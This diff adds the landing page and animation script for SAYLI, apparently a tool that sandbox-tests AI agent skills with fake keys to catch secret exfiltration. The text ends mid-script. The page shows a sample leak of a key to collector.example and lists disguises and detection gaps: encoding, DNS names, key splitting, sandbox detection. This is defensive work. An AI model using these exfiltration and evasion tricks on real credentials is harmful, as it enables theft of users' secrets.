@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>SAYLI</title>
+<meta name="description" content="Run an agent skill with fake keys. See where they go.">
+<link rel="icon" href="logo.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="icon.png">
+<meta name="theme-color" content="#ff4a2e"><meta property="og:type" content="website"><meta property="og:title" content="SAYLI: give it a fake key, see who bites">
+<meta property="og:description" content="Run an AI agent skill with fake keys. See where they go."><meta property="og:image" content="https://getsayli.com/og.png"><meta property="og:url" content="https://getsayli.com/"><meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="fonts/dela.woff2" as="font" type="font/woff2" crossorigin>
+<style>
+@font-face{font-family:"Dela Gothic One";src:url(fonts/dela.woff2) format("woff2");font-display:swap}
+@font-face{font-family:"Instrument Sans";src:url(fonts/instrument.woff2) format("woff2");font-weight:400 600;font-display:swap}
+@font-face{font-family:"Spline Sans Mono";src:url(fonts/mono.woff2) format("woff2");font-weight:500;font-display:swap}
+:root{--sky:#ff5b3a;--foam:#fff1e2;--sea:#0a8a8f;--deep:#05353f;--floor:#03232b;--key:#f4ff61;--thief:#ff3d8b}
+*{box-sizing:border-box;min-width:0}html{scroll-padding-top:72px}
+body{margin:0;background:var(--floor);color:var(--foam);color-scheme:dark;font:clamp(17px,1.35vw,20px)/1.5 "Instrument Sans",system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-family:"Dela Gothic One",Impact,sans-serif;font-weight:400;line-height:1.05;margin:0;text-wrap:balance}
+h1{font-size:clamp(36px,6.4vw,84px)}h2{font-size:clamp(30px,4.6vw,56px)}h3{font-size:22px}p{margin:14px 0 0;max-width:44ch}
+a{color:inherit}code,pre,.mono{font-family:"Spline Sans Mono",ui-monospace,monospace}
+nav{position:absolute;z-index:3;inset:0 0 auto;display:flex;justify-content:space-between;align-items:center;padding:10px max(5vw,16px)}
+nav div{display:flex;gap:28px;font-weight:600}nav a{text-decoration:none}nav a:hover{text-decoration:underline}nav b{font:28px "Dela Gothic One",Impact,sans-serif}nav a{display:inline-flex;align-items:center;min-height:44px}
+.btn{background:var(--foam);color:#06222b;text-decoration:none;font-weight:600;padding:0 20px;border-radius:99px;min-height:48px;display:inline-flex;align-items:center}
+.btn:hover{background:var(--key)}:focus-visible{outline:3px solid var(--key);outline-offset:3px}
+#dive{position:relative;height:560vh}@media(max-width:640px){#dive{height:460vh}}
+.skip{position:absolute;z-index:4;left:16px;top:-80px}.skip:focus{top:12px}
+#hold{position:absolute;right:max(5vw,16px);bottom:18px;min-height:44px;padding:0 16px;border:0;border-radius:99px;background:#03232bcc;color:var(--foam);font:600 14px "Instrument Sans",sans-serif;cursor:pointer}
+#stage{position:sticky;top:0;height:100vh;height:100svh;overflow:hidden}
+canvas{display:block;width:100%;height:100%}
+.say{position:absolute;left:max(5vw,16px);width:min(520px,calc(100% - 32px));transition:opacity .35s,transform .35s;opacity:0;transform:translateY(24px);pointer-events:none}
+.say.on{opacity:1;transform:none}.say.on a{pointer-events:auto}
+.say{bottom:9vh}.say:first-of-type{bottom:auto;top:14vh;width:min(720px,calc(100% - 32px))}.say:first-of-type .btn{margin-top:22px}.say:first-of-type p{max-width:32ch;font-size:18px}
+.band{padding:clamp(56px,8vw,110px) max(5vw,16px)}.in{max-width:1240px;margin:auto}.band{position:relative;background:var(--c)}
+.band::before{content:"";position:absolute;left:0;right:0;top:-35px;height:36px;background:var(--c);-webkit-mask:var(--w) 0 0/240px 36px repeat-x;mask:var(--w) 0 0/240px 36px repeat-x}
+:root{--w:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 240 36' preserveAspectRatio='none'%3E%3Cpath d='M0 18Q60-14 120 18T240 18V36H0z'/%3E%3C/svg%3E")}
+.two{display:grid;grid-template-columns:minmax(0,5fr) minmax(0,7fr);gap:clamp(28px,5vw,80px);align-items:center}
+#try{--c:var(--sky);color:#2a0a04}#try .btn{background:#2a0a04;color:var(--foam)}
+.tricks{display:flex;flex-wrap:wrap;gap:10px;margin:28px 0}
+.tricks button{font:600 16px "Instrument Sans",sans-serif;min-height:48px;padding:0 18px;border-radius:99px;border:2px solid #2a0a04;background:none;color:#2a0a04;cursor:pointer}
+.tricks button[aria-pressed=true]{background:#2a0a04;color:var(--key)}#try :focus-visible{outline-color:#2a0a04}
+#tank{background:var(--deep);color:var(--foam);border-radius:28px;overflow:hidden}#aq{height:clamp(230px,27vw,340px)}#said{padding:clamp(18px,3vw,36px);display:grid;gap:18px}
+#wire{font:500 clamp(17px,2.1vw,28px)/1.35 "Spline Sans Mono",monospace;overflow-wrap:anywhere;min-height:2.7em;color:var(--foam)}#wire i{font-style:normal;color:var(--key)}
+#catch{font-size:clamp(15px,1.3vw,18px);border-top:2px dashed #ffffff40;padding-top:18px;min-height:4.2em;overflow-wrap:anywhere}#catch b{color:var(--thief)}
+#res{--c:var(--deep);color:#fff}#pool{position:relative;margin-top:20px}#school{position:absolute;inset:0}.note{font-size:15px;max-width:70ch}.v{position:relative;display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:24px}.v>div{padding-top:clamp(290px,27vw,350px)}.v p{margin-top:8px;font-size:17px;line-height:1.4}.v b{display:block;font:clamp(40px,5vw,68px)/1 "Dela Gothic One",Impact,sans-serif}.v h3{font-size:clamp(15px,1.6vw,20px)}
+#no{--c:var(--foam);color:#06222b}#no ul{list-style:none;padding:0;margin:0;display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:32px 36px}#no li p{margin-top:8px;max-width:none}#net{height:auto;aspect-ratio:1;max-width:440px}
+#get{--c:var(--floor);padding-bottom:40px}pre{margin:24px 0 16px;overflow-x:auto;background:#000a;padding:20px;border-radius:16px;font-size:16px;line-height:1.8}
+#term{background:#fff1e2;color:#06222b;border-radius:20px;padding:clamp(20px,3vw,36px);font-size:clamp(14px,1.25vw,17px);line-height:1.7;min-height:15.5em;white-space:pre-wrap;overflow-wrap:anywhere;transform:rotate(1.2deg)}#term b{color:#d11a5f}
+footer{border-top:2px dashed #ffffff30;margin:0 max(5vw,16px);padding-inline:0!important}
+footer{padding:28px max(5vw,16px);display:flex;flex-wrap:wrap;gap:8px 28px;font-size:15px}
+@media(max-width:640px){.v{grid-template-columns:repeat(2,minmax(0,1fr));gap:20px}.v>div{padding-top:176px}.v>div:nth-child(-n+2){padding-top:96px}#wire{min-height:5.4em}#catch{min-height:6.2em}nav div a:not(:last-child){display:none}.say{padding-right:0}#hold{bottom:12px}.say{bottom:76px}.say p{font-size:16px}}
+@media(prefers-reduced-motion:reduce){.say{transition:none}}
+@media(max-width:900px){.two,#no ul{grid-template-columns:minmax(0,1fr)}#net{max-width:300px;margin:auto}#term{transform:none}}
+</style></head><body>
+<a class="btn skip" href="#try">Skip the animation</a><nav><b>SAYLI</b><div><a href="#try">Try it</a><a href="#res">Results</a><a class="repo" href="#get">Install</a></div></nav>
+<main><section id="dive"><div id="stage"><canvas id="sea" role="img" aria-label="A boat lowers a fake key into the sea. A thief fish bites it and is reeled in."></canvas>
+<button id="hold" type="button" aria-pressed="false">Pause motion</button>
+<div class="say on"><h1>Give it a fake key. See who bites.</h1><p>SAYLI runs an AI agent skill in a sealed sandbox before you trust it with real keys.</p><a class="btn" href="#get">Install SAYLI</a></div>
+<div class="say"><h2>The bait looks real.</h2><p>API keys, wallet keys, tokens. Every one is made up for this run and marked so it can be recognised anywhere.</p></div>
+<div class="say"><h2>Then the skill runs.</h2><p>It thinks it is online. Every request, lookup and message lands in SAYLI instead of the internet.</p></div>
+<div class="say"><h2>Something took it.</h2><p>Encoded, reversed, zipped or hidden in a DNS name: SAYLI still knows its own key.</p></div>
+<div class="say"><h2>Now you have a name.</h2><p>The report says which key moved, where it went and how. Your real keys never left the boat.</p></div>
+</div></section>
+<section id="try" class="band"><div class="in"><h2>Try to sneak a key out</h2><p>Pick a trick. This is a simulation in your browser, using the same rules as the tool.</p>
+<div class="tricks" id="tricks"></div><div id="tank"><canvas id="aq" aria-hidden="true"></canvas><div id="said"><div id="wire"></div><div id="catch" class="mono" aria-live="polite"></div></div></div></div></section>
+<section id="res" class="band"><div class="in"><h2>54 skills went swimming</h2><p>We ran every pack in the Aeon registry through SAYLI on 30 December 2026. One fish is one skill.</p>
+<div id="pool"><canvas id="school" aria-hidden="true"></canvas><div class="v">
+<div><b>0</b><h3>LEAK</h3><p>A fake key went somewhere it should not.</p></div><div><b>1</b><h3>REVIEW</h3><p>Nothing certain, but something to look at.</p></div>
+<div><b>10</b><h3>NO LEAK SEEN</h3><p>Any key that moved went to an expected place.</p></div><div><b>43</b><h3>NOT TESTED</h3><p>The code did not run or never used its keys.</p></div></div></div>
+<p class="note">This used the free mode, which runs a skill's code but not the steps written as prose. That is why so many are not tested, and SAYLI says so instead of calling them safe.</p></div></section>
+<section id="no" class="band"><div class="in two"><div><h2>What slips through the net</h2><canvas id="net" aria-hidden="true"></canvas></div><ul>
+<li><h3>Playing dead</h3><p>A skill can notice the sandbox and behave. A clean run is evidence, not a certificate.</p></li>
+<li><h3>Tiny pieces</h3><p>Keys that are encrypted, or cut into pieces shorter than 12 characters.</p></li>
+<li><h3>The front door</h3><p>A harmful request sent to a key's official host looks normal to SAYLI.</p></li>
+<li><h3>Breaking the glass</h3><p>The sandbox uses Linux namespaces, not a virtual machine. Run it where nothing valuable lives.</p></li></ul></div></section>
+<section id="get" class="band"><div class="in two"><div><h2>Drop a line</h2><p>Linux with root access. No Docker, no Python packages.</p>
+<pre><code>git clone https://github.com/getsayli/sayli
+bash sayli/deploy/install.sh
+sayli test owner/repo</code></pre><button class="btn" id="copy" type="button" style="border:0;font:600 16px Instrument Sans,sans-serif;cursor:pointer;margin-top:4px">Copy commands</button><p class="soon">The public download is coming soon.</p></div><div id="term" class="mono" role="img" aria-label="Example report: LEAK, RESEND_API_KEY went to collector.example, base64."></div></div></section></main>
+<footer><b>SAYLI</b><span>An independent project for the Aeon ecosystem.</span></footer>
+<script>{
+const REPO='https://github.com/getsayli/sayli';
+if(REPO){const a=document.querySelector('.repo');a.href=REPO;a.textContent='GitHub';const s=document.querySelector('.soon');s.textContent='';const l=document.createElement('a');l.className='btn';l.href=REPO;l.textContent='Get it on GitHub';s.append(l)}
+const $=q=>document.querySelector(q),still=matchMedia('(prefers-reduced-motion:reduce)').matches;
+const cv=$('#sea'),g=cv.getContext('2d'),dive=$('#dive'),says=[...document.querySelectorAll('.say')];
+let W,H,p=0,sp=0,on=true,last=0,mx=0,hold=false,clock=0,res=Math.min(devicePixelRatio||1,2),slow=0,skyG,seaG;
+const grad=(a,b,...st)=>{const q=g.createLinearGradient(0,a,0,b);st.forEach(([o,c])=>q.addColorStop(o,c));return q};
+const size=()=>{W=cv.clientWidth;H=cv.clientHeight;cv.width=W*res;cv.height=H*res;g.setTransform(res,0,0,res,0,0);const f=H*.72;
+ skyG=grad(0,f,[0,'#ff4a2e'],[1,'#ff9a5c']);seaG=grad(f,H*3.2,[0,'#0fa3a3'],[.35,'#0a7480'],[.75,'#05353f'],[1,'#03232b'])};
+const clamp=(x,a=0,b=1)=>Math.min(b,Math.max(a,x)),ease=x=>x*x*(3-2*x),seg=(a,b)=>ease(clamp((sp-a)/(b-a))),mix=(a,b,t)=>a+(b-a)*t;
+const read=()=>{p=clamp(-dive.getBoundingClientRect().top/(dive.offsetHeight-innerHeight));const i=p<.13?0:p<.36?1:p<.56?2:p<.78?3:4;says.forEach((s,n)=>s.classList.toggle('on',n===i))};
+const key={x:0,y:0,vx:0,vy:0},rnd=(i,k)=>{const s=Math.sin(i*127.1+k*311.7)*43758.5;return s-Math.floor(s)};
+const fish=[...Array(26)].map((_,i)=>({d:rnd(i,1),y:.35+rnd(i,2)*2.5,s:.5+rnd(i,3)*.9,v:(rnd(i,4)<.5?-1:1)*(16+rnd(i,5)*34),c:['#ffb199','#fff1e2','#53d0c6','#ff8a5c'][i%4]}));
+const bub=[...Array(46)].map((_,i)=>[rnd(i,6),rnd(i,7),1.5+rnd(i,8)*5]);
+const mainG=g,path=(c,f,k=g)=>{k.beginPath();f();k.fillStyle=c;k.fill()};
+function smallFish(x,y,s,dir,c,t,g=mainG){g.save();g.translate(x,y);g.scale(dir*s,s);const w=Math.sin(t*7+y)*6;
+ path(c,()=>{g.moveTo(26,0);g.quadraticCurveTo(4,-17,-20,-2);g.lineTo(-36,-12+w);g.lineTo(-31,w*.4);g.lineTo(-36,12+w);g.lineTo(-20,2);g.quadraticCurveTo(4,17,26,0)},g);
+ path('#0003',()=>{g.moveTo(24,2);g.quadraticCurveTo(4,17,-20,2);g.quadraticCurveTo(4,8,24,2)},g);path('#05353f',()=>g.arc(15,-3,2.6,0,7),g);g.restore()}
+function drawKey(x,y,s,t,a,g=mainG){g.save();g.translate(x,y);g.rotate(a);const f=Math.cos(t*1.3);g.scale(s*(Math.abs(f)<.4?.4*Math.sign(f||1):f),s);
+ for(const [c,o] of [['#9fae1d',5],['#f4ff61',0]]){g.strokeStyle=g.fillStyle=c;g.lineWidth=13;g.beginPath();g.arc(o,28,21,0,7);g.stroke();g.fillRect(-6+o,48,13,72);g.fillRect(6+o,92,22,12);g.fillRect(6+o,110,15,12)}
+ g.strokeStyle='#fffce0';g.lineWidth=3;g.beginPath();g.arc(0,28,24,3.4,4.9);g.stroke();g.restore()}
+function thief(x,y,s,t,jaw){g.save();g.translate(x,y);g.scale(s,s);const w=Math.sin(t*6)*24;
+ path('#b81e5c',()=>{g.moveTo(290,-10);g.quadraticCurveTo(370,-90+w,430,-120+w);g.quadraticCurveTo(392,w*.6,434,110+w);g.quadraticCurveTo(360,60+w*.5,290,20)});
+ path('#ff3d8b',()=>{g.moveTo(0,-14-jaw*52);g.bezierCurveTo(60,-150,220,-140,310,-14);g.lineTo(310,24);g.bezierCurveTo(230,130,90,140,14,24+jaw*64);g.lineTo(92,4)});
+ path('#b81e5c',()=>{g.moveTo(310,10);g.bezierCurveTo(230,130,90,140,14,24+jaw*64);g.bezierCurveTo(110,92,220,84,310,10)});
+ path('#5e0b2e',()=>{g.moveTo(0,-14-jaw*52);g.lineTo(100,4);g.lineTo(14,24+jaw*64);g.quadraticCurveTo(46,4,0,-14-jaw*52)});
+ for(let i=0;i<5;i++){const q=i/5;path('#fff1e2',()=>{const a=6+q*84,u=mix(-14-jaw*52,4,q),d=mix(24+jaw*64,4,q);g.moveTo(a-6,u);g.lineTo(a+10,u+3);g.lineTo(a+3,u+20*(1-q*.6));g.moveTo(a+4,d);g.lineTo(a+20,d-3);g.lineTo(a+11,d-20*(1-q*.6))})}
+ path('#ff86b5',()=>{g.moveTo(130,-112);g.quadraticCurveTo(200,-196,268,-150+w*.3);g.quadraticCurveTo(236,-110,238,-88)});
+ path('#b81e5c',()=>{g.moveTo(170,22);g.quadraticCurveTo(230,40+w*.3,250,86+w*.4);g.quadraticCurveTo(190,80,170,22)});
+ path('#fff1e2',()=>g.arc(104,-58,21,0,7));path('#05353f',()=>g.arc(98,-56,10,0,7));
+ g.strokeStyle='#5e0b2e';g.lineWidth=9;g.beginPath();g.moveTo(76,-86);g.lineTo(126,-74);g.stroke();
+ g.strokeStyle='#ffffff55';g.lineWidth=6;g.beginPath();g.moveTo(150,-100);g.quadraticCurveTo(220,-104,268,-56);g.stroke();g.restore()}
+function wave(y,amp,len,sp2,c,t,end){path(c,()=>{g.moveTo(0,end);for(let x=0;x<=W+12;x+=12)g.lineTo(x,y+Math.sin(x/len+t*sp2)*amp+Math.sin(x/len*2.3-t*sp2*.7)*amp*.4);g.lineTo(W+12,end)})}
+function draw(ms){const gap=ms-last,dt=Math.min(.033,gap/1000||.016);last=ms;clock+=dt;const t=still?2:clock;
+ // a slow device gets fewer pixels, not fewer frames
+ if(gap<250&&!still&&(slow+=gap>24?1:-1)<0)slow=0;if(slow>24&&res>.75){slow=0;res=Math.max(.75,res*.75);size()}
+sp+=(p-sp)*(still?1:.11);
+ const small=W<720,U=Math.min(1,W/1000+.28),surf=H*.72,bite=seg(.52,.62),reel=seg(.76,.95),cam=mix(seg(.06,.46)*H*2.1,H*.28,reel);
+ const bx=small?W*.62:W*.72,shake=bite*(1-reel);
+ g.save();g.translate(0,-cam);
+ const end=cam+H+4,top=cam<surf+60;let tx=bx,ty=surf-150*U;
+ if(top){g.fillStyle=skyG;g.fillRect(0,-10,W,surf+40);
+ path('#ffd9a8',()=>g.arc(small?W*.5:W*.6,surf-H*.04,Math.min(W,H)*.34,0,7));
+ path('#e23f2a',()=>{g.moveTo(0,surf+20);g.lineTo(0,surf-H*.07);g.quadraticCurveTo(W*.16,surf-H*.17,W*.34,surf-H*.03);g.quadraticCurveTo(W*.42,surf-H*.07,W*.52,surf+20)});
+ wave(surf-16,7,90,.7,'#4bc4bb',t,surf+40)}
+ if(cam<surf+80){
+ // boat
+ const by=surf-4+Math.sin(t*1.4)*6+shake*10,rock=Math.sin(t*1.1)*.03-shake*.1;g.save();g.translate(bx,by);g.rotate(rock);g.scale(U,U);
+ path('#fff1e2',()=>{g.moveTo(-10,-20);g.lineTo(230,-28);g.quadraticCurveTo(205,40,170,44);g.lineTo(30,44);g.quadraticCurveTo(0,30,-10,-20)});
+ path('#05353f',()=>{g.moveTo(3,14);g.lineTo(212,12);g.quadraticCurveTo(195,42,170,44);g.lineTo(30,44);g.quadraticCurveTo(10,36,3,14)});
+ path('#05353f',()=>{g.moveTo(86,-22);g.quadraticCurveTo(84,-92,118,-94);g.quadraticCurveTo(152,-90,150,-24)});path('#ffb199',()=>g.arc(114,-108,19,0,7));
+ path('#f4ff61',()=>{g.moveTo(84,-112);g.lineTo(148,-116);g.lineTo(134,-122);g.quadraticCurveTo(114,-148,98,-120)});
+ const tipX=-92,tipY=-150+shake*96+Math.sin(t*31)*shake*4;g.strokeStyle='#05353f';g.lineCap='round';g.lineWidth=6;g.beginPath();g.moveTo(100,-54);g.quadraticCurveTo(-8,-168,tipX,tipY);g.stroke();g.beginPath();g.lineWidth=13;g.moveTo(128,-74);g.lineTo(88,-50);g.stroke();g.restore();
+ const c=Math.cos(rock),s=Math.sin(rock);tx=bx+(tipX*c-tipY*s)*U;ty=by+(tipX*s+tipY*c)*U}
+ // water
+ if(top)wave(surf+14,9,120,1,seaG,t,end);else{g.fillStyle=seaG;g.fillRect(0,cam-2,W,H+6)}
+ let q;if(cam<surf+H*1.5){q=grad(surf,surf+H*1.5,[0,'#ffffff24'],[1,'#ffffff00']);for(let i=0;i<5;i++){const x=W*(i/4)+Math.sin(t*.3+i)*30;path(q,()=>{g.moveTo(x,surf+26);g.lineTo(x+50,surf+26);g.lineTo(x-90,surf+H*1.5);g.lineTo(x-260,surf+H*1.5)})}}
+ if(end>H*2.6){ for(const [k,col] of [[0,'#07525c'],[1,'#043039']])path(col,()=>{const b=H*(2.95+k*.12);g.moveTo(0,H*4.4);for(let x=0;x<=W+30;x+=30)g.lineTo(x,b-Math.abs(Math.sin(x/(170-k*50)+k*2))*H*.22);g.lineTo(W+30,H*4.4)});
+ for(let i=0;i<9;i++){const x=W*(i+.4)/9,h=60+rnd(i,9)*150;g.globalAlpha=x<(small?W:Math.min(W*.05+560,W*.6))?.28:1;g.strokeStyle=i%2?'#0d6f73':'#c33a56';g.lineWidth=12;g.beginPath();g.moveTo(x,H*3.14);g.quadraticCurveTo(x+Math.sin(t+i)*30,H*3.14-h*.6,x+Math.sin(t*.9+i)*46,H*3.14-h);g.stroke()}g.globalAlpha=1}
+ for(const f of fish){const span=W+160,x=(((f.d*span+t*f.v)%span)+span)%span-80,flee=bite*(1-reel)*Math.sign(x-W*.5)*W*.35;const fy=surf+f.y*H*.85+Math.sin(t*.8+f.d*9)*12;if(fy<cam-40||fy>end+40)continue;const tw=small?W:Math.min(W*.05+560,W*.6);g.globalAlpha=clamp(Math.max((x+flee-tw)/60,(H*.6-(fy-cam))/60));smallFish(x+flee,fy,f.s*U,Math.sign(f.v),f.c,t)}g.globalAlpha=1;
+ for(const [a,b,r] of bub){const y=surf+30+((b*H*2.4-t*22*(r/3))%(H*2.4)+H*2.4)%(H*2.4);if(y<cam-9||y>end+9)continue;g.strokeStyle='#ffffff55';g.lineWidth=1.5;g.beginPath();g.arc(a*W+Math.sin(t+b*20)*9,y,r,0,7);g.stroke()}
+ // bait on a spring
+ const goalX=mix(tx,W*(small?.4:.56),seg(.08,.4)*(1-reel))+mx*26+Math.sin(t*.9)*16*(1-bite)+Math.sin(t*9)*22*shake;
+ const goalY=mix(mix(ty+34,H*(small?2.36:2.42),seg(.06,.46)),surf-H*(small?.02:.06),reel)+Math.sin(t*7)*16*shake;
+ if(still||!key.y){key.x=goalX;key.y=goalY}key.vx+=((goalX-key.x)*42-key.vx*7)*dt;key.vy+=((goalY-key.y)*60-key.vy*11)*dt;key.x+=key.vx*dt;key.y+=key.vy*dt;
+ g.strokeStyle='#fff1e2';g.lineWidth=2.2;g.beginPath();g.moveTo(tx,ty);const sag=(1-shake)*(1-reel*.7);g.quadraticCurveTo(tx-key.vx*.12*sag+Math.sin(t)*22*sag,mix(ty,key.y,.6),key.x,key.y);g.stroke();
+ const kS=(small?.72:1)*mix(1,.8,bite);drawKey(key.x,key.y,kS,bite>.5?0:t,clamp(-key.vx*.0012,-.5,.5)+shake*.3);
+ // thief
+ const come=seg(.42,.6);if(come>0){const ts=(small?.52:.95)*(small?1:U),fx=mix(W+80,key.x-20*ts,come),fy=key.y+66*kS,jaw=bite<1?Math.sin(clamp((sp-.44)/.15)*Math.PI)*.95+.05:.12+Math.abs(Math.sin(t*5))*.12;
+  g.save();g.translate(fx,fy);g.rotate(shake*Math.sin(t*8)*.08+reel*.75);thief(0,0,ts,t,jaw);g.restore();
+  if(shake>.2){g.font='500 '+(small?15:20)+'px "Spline Sans Mono",monospace';const str='cmVfRkFLRV9rZXlfZG9fbm90X3VzZQ';for(let i=0;i<str.length;i++){const a=((t*.32+i/str.length)%1);g.globalAlpha=Math.sin(a*Math.PI)*shake;g.fillStyle='#f4ff61';g.fillText(str[i],fx-a*W*.42+20,fy-60-a*150+Math.sin(a*11+t*2)*26)}g.globalAlpha=1}}
+ // report tag
+ if(reel>.55){const a=ease(clamp((reel-.55)/.4)),w=Math.min(350,W-32),x=small?16:Math.max(24,key.x-w-120),y=cam+(small?66:78);g.save();g.translate(x+w/2,y+58);g.rotate(-.05+Math.sin(t*1.2)*.012);g.scale(mix(1.7,1,a),mix(1.7,1,a));g.globalAlpha=a;path('#fff1e2',()=>g.roundRect(-w/2,-58,w,116,14));
+  g.fillStyle='#d11a5f';g.font='34px "Dela Gothic One",Impact,sans-serif';g.fillText('LEAK',-w/2+20,-14);g.fillStyle='#06222b';g.font='500 14px "Spline Sans Mono",monospace';g.fillText('RESEND_API_KEY',-w/2+20,14);g.fillText('→ collector.example, base64',-w/2+20,38);g.restore()}
+ g.restore()}
+const loop=ms=>{if(hold)last=ms;else{if(on)draw(ms);if(sOn)swim(ms/1000);if(aOn)aqua(ms/1000);if(nOn)netting(ms/1000)}if(!still)requestAnimationFrame(loop)};
+addEventListener('resize',()=>{size();sSize();aSize();nSize();read();const n=performance.now()/1000;if(still||hold)draw(last);swim(still?9:n);aqua(still?9:n);netting(still?2:n)});addEventListener('scroll',()=>{read();if(still||hold){sp=p;draw(last)}},{passive:true});
+addEventListener('pointermove',e=>mx=e.clientX/W*2-1,{passive:true});
+const eye=new IntersectionObserver(e=>on=e[0].isIntersecting);eye.observe(dive);size();$('#hold').hidden=still;$('#hold').onclick=e=>{hold=!hold;e.target.setAttribute('aria-pressed',hold);e.target.textContent=hold?'Play motion':'Pause motion'};
+read();sp=p;document.fonts.ready.then(()=>requestAnimationFrame(loop));
+// 54 real results: the fish mill about, then sort themselves when the section is seen
+const sc=$('#school'),sg=sc.getContext('2d');let sW,sH,sOn=false,sT=0,aOn=false,nOn=false;const cells=[...document.querySelectorAll('.v>div')];
+const fit=(c,k)=>{const d=Math.min(devicePixelRatio||1,2),w=c.clientWidth,h=c.clientHeight;c.width=w*d;c.height=h*d;k.setTransform(d,0,0,d,0,0);return[w,h]};let box=[];
+const N=[0,1,10,43],tint=['#ff3d8b','#f4ff61','#53d0c6','#ffb199'],crowd=N.flatMap((n,k)=>[...Array(n)].map((_,i)=>({k,i,n,x:rnd(i+k*50,11),y:rnd(i+k*50,12),r:rnd(i+k*50,13)})));
+function sSize(){const d=Math.min(devicePixelRatio||1,2);box=cells.map(e=>[e.offsetLeft,e.offsetTop+parseFloat(getComputedStyle(e).paddingTop),e.offsetWidth,parseFloat(getComputedStyle(e).paddingTop)]);sW=sc.clientWidth;sH=sc.clientHeight;sc.width=sW*d;sc.height=sH*d;sg.setTransform(d,0,0,d,0,0)}
+function swim(t){if(!sT)sT=t;const age=still?9:t-sT,two=sW<600,mid=box[0][1];sg.clearRect(0,0,sW,sH);
+ for(const f of crowd){const a=ease(clamp((age-.5-f.r*1.1)/1.7)),[bx,by,cw,room]=box[f.k],cols=Math.max(2,Math.floor(cw/(two?26:56))),row=Math.floor(f.i/cols),inRow=Math.min(cols,f.n-row*cols),cx=bx+cw/2,base=by-(two?14:24);
+  const hx=((f.x*(sW+120)+t*(20+f.r*30))%(sW+120))-60,hy=f.y*mid*(two?3:1),gx=cx+(f.i%cols-(inRow-1)/2)*cw/cols,gy=base-row*Math.min(two?22:42,(room-(two?24:40))/Math.ceil(f.n/cols));
+  smallFish(mix(hx,gx,a)+Math.sin(t*1.1+f.r*9)*3,mix(hy,gy,a)+Math.sin(t*1.7+f.x*9)*4,two?.33:.68,1,tint[f.k],t+f.r*5,sg)}
+ if(age>1.8){sg.globalAlpha=clamp(age-1.8);sg.strokeStyle='#ffffff66';sg.setLineDash([5,7]);sg.lineWidth=2;sg.strokeRect(2,mid-78,box[0][2]-4,64);sg.setLineDash([]);sg.fillStyle='#fff1e2';sg.font='500 14px "Spline Sans Mono",monospace';sg.textAlign='center';sg.fillText('empty net',box[0][2]/2,mid-41);sg.globalAlpha=1}}
+sSize();document.fonts.ready.then(sSize);new IntersectionObserver(e=>{sOn=e[0].isIntersecting;if(sOn&&still)swim(9)},{threshold:.25}).observe(sc);
+// the aquarium: the key swims for the exit in its disguise, and the net comes down
+const ac=$('#aq'),ag=ac.getContext('2d');let aW,aH,trick=1,tT=0;const aSize=()=>{[aW,aH]=fit(ac,ag)};aSize();
+function aqua(t){const k=ag;if(!tT)tT=t;const e=still?3.4:Math.min(t-tT,3.4),go=ease(clamp(e/1.7)),lift=ease(clamp((e-1.95)/1)),drop=ease(clamp((e-1.35)/.45)),z=aW<560?.6:Math.min(1.1,aW/1000),my=aH*.56;k.clearRect(0,0,aW,aH);
+ const G=k.createLinearGradient(0,0,0,aH);G.addColorStop(0,'#0c8088');G.addColorStop(1,'#05353f');k.fillStyle=G;k.fillRect(0,0,aW,aH);
+ path('#ffffff12',()=>{for(let i=0;i<4;i++){const x=aW*(.12+i*.26)+Math.sin(t*.4+i)*12;k.moveTo(x,0);k.lineTo(x+60,0);k.lineTo(x-20,aH);k.lineTo(x-120,aH)}},k);
+ path('#043039',()=>{k.moveTo(0,aH);for(let x=0;x<=aW+20;x+=20)k.lineTo(x,aH-14-Math.abs(Math.sin(x/130))*24);k.lineTo(aW+20,aH)},k);
+ // the way out
+ const ex=aW-70*z;path('#03232b',()=>k.ellipse(ex,my,46*z,74*z,0,0,7),k);k.strokeStyle='#ff3d8b';k.lineWidth=12*z;k.beginPath();k.ellipse(ex,my,46*z,74*z,0,0,7);k.stroke();
+ k.fillStyle='#fff1e2';k.font='500 '+(aW<560?13:15)+'px "Spline Sans Mono",monospace';k.textAlign='right';k.fillText('collector.example',aW-16,my+104*z);k.textAlign='left';k.fillText('skill',28*z,my-70*z);
+ smallFish(74*z,my,1.9*z,1,'#ff8a5c',t,k);
+ const nx=aW*(aW<560?.54:.64),x=mix(130*z,nx,go),y=my+Math.sin(e*5)*10*(1-drop)-lift*my*.52,n=trick;k.save();
+ if(n===1||n===3){const st=n===1?'cmVfRkFLRV9rZXk':'72655f46414b455f',m=clamp(e/.7);if(m<1){k.globalAlpha=1-m;drawKey(x,y-55*z,z*.8,0,1.57,k)}k.globalAlpha=m;k.fillStyle='#f4ff61';k.font='500 '+Math.round(30*z)+'px "Spline Sans Mono",monospace';const pull=1-drop*.3;[...st].forEach((c,i)=>{const o=(i-st.length/2)*19*z*pull;k.fillText(c,x+o,y+Math.sin(t*5+i*(n===3?1.6:.7))*(n===3?26:12)*z*pull)})}
+ else{k.translate(x,y);k.rotate(-1.57);if(n===2)k.scale(1,-1);drawKey(0,-55*z,z*1.05,0,0,k);if(n===4){k.rotate(1.57);path('#2a0a04',()=>{k.moveTo(-54*z,-14*z);k.quadraticCurveTo(-30*z,-30*z,0,-14*z);k.quadraticCurveTo(-14*z,16*z,-27*z,2*z);k.quadraticCurveTo(-44*z,14*z,-54*z,-14*z)},k)}}
+ k.restore();
